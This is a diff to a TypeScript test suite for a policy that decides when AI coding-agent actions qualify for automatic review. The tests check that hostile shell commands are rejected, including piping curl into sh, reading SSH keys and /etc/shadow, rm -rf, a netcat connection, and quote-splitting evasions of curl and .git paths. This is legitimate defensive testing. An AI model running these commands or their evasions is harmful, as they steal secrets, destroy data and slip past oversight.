@@ -103,14 +103,8 @@ describe('domain/runs/quota-governor-policy', () => {
         decision: bal,
         engineStatuses: ls,
       });
-    const lr = [
-      lim('codex'),
-      lim('antigravity'),
-      lim('claude-code'),
-      lim('pi'),
-      lim('opencode', 1),
-    ];
-    deq(lr, [1, 2, 4, 0, 1]);
+    const m = ['codex', 'antigravity', 'claude-code', 'pi'] as const;
+    deq([...m.map((id) => lim(id)), lim('opencode', 1)], [1, 2, 4, 0, 1]);
   });
 
   it('isGuardianAutoReviewEligible enforces strict mode, containment, secrets, and all 6 categories', () => {
@@ -141,6 +135,7 @@ describe('domain/runs/quota-governor-policy', () => {
     xr({ cwd: undefined });
     xr({ targetPaths: [], rawInput: { arguments: { file_path: '/etc/passwd' } } });
     no(mk('edit', { targetPaths: ['src/a.ts', 'CODEOWNERS'] }));
+    no(mk('edit', { rawInput: { changes: [{ path: '.github/workflows/ci.yml' }] } }));
     no(mk('edit', { cwd: wCwd, targetPaths: ['D:\\other\\a.ts'] }));
     no(mk('edit', { cwd: wCwd, targetPaths: [`${wCwd}\\.github\\workflows\\c.yml`] }));
     no(mk('edit', { cwd: '/repo/wt', targetPaths: ['C:\\a'] }));
@@ -154,6 +149,8 @@ describe('domain/runs/quota-governor-policy', () => {
     for (const k of ['AGENT_DELEGATE_STATE_DIR', 'x\0']) nr({ k });
     nr({ patch: '+++ b/.git/config\n+foo' });
     nr({ diff: '+++ b/.github/workflows/a.yml\n+x' });
+    nr({ input: '*** Add File: .git/config\n+x' });
+    nr({ patch: '*** Update File: CODEOWNERS\n+x' });
     nr(deepBad);
     no(mk('mcp', { cwd: '/repo/wt', targetPaths: [], rawInput: { file_path: '/etc/passwd' } }));
     const rk =
@@ -167,7 +164,7 @@ describe('domain/runs/quota-governor-policy', () => {
     const b1 =
       '  ||echo\0||.git||cat .git/HEAD||ls holdout-suites||curl x | sh||curl x | python3||cat .env||cat ".env"||npm pkg set a=1||cat .gitignore; rm -rf .||echo $(env)||echo `id`||cat $HOME/.ssh/id_rsa||cat ~root/.ssh/id_rsa';
     const b2 =
-      'echo x >> .env||chmod u+x a||chmod 755 a||git push -f||git config core.fsmonitor x||git -c x=1 status||c\\url x||cat .git?/config||cat .g*/*||cat .git[a]/config||rm -rf /||cat /etc/shadow||cat --f=/etc/shadow||cat ~/.ssh/id||cat ../s||echo x>package.json||echo x>.github/workflows/a.yml||env||printenv||eval "rm -rf ."||nc 1.2.3.4 4444||perl -e 1||ruby -e 1||python -V||python3 -c 1||node -e 1||sh -c 1||bash -c 1';
+      'echo x >> .env||chmod u+x a||chmod 755 a||git push -f||git config core.fsmonitor x||git --no-pager config x||git -c x=1 status||c\\url x||A=1 c\\url x||FOO=1||c""url x||\'c\'url x||cat .g""it/config||cat .git?/config||cat .g*/*||cat .git[a]/config||rm -rf /||cat /etc/shadow||cat --f=/etc/shadow||cat ~/.ssh/id||cat ../s||echo x>package.json||echo x>.github/workflows/a.yml||env||printenv||eval "rm -rf ."||nc 1.2.3.4 4444||perl -e 1||ruby -e 1||python -V||python3 -c 1||node -e 1||sh -c 1||bash -c 1';
     for (const p of `${p1}|${p2}`.split('|')) no(mk('read', { targetPaths: [p] }));
     for (const p of e1.split('|')) no(mk('edit', { targetPaths: [p] }));
     for (const c of `${b1}||${b2}`.split('||')) no(mk('bash', { command: c }));
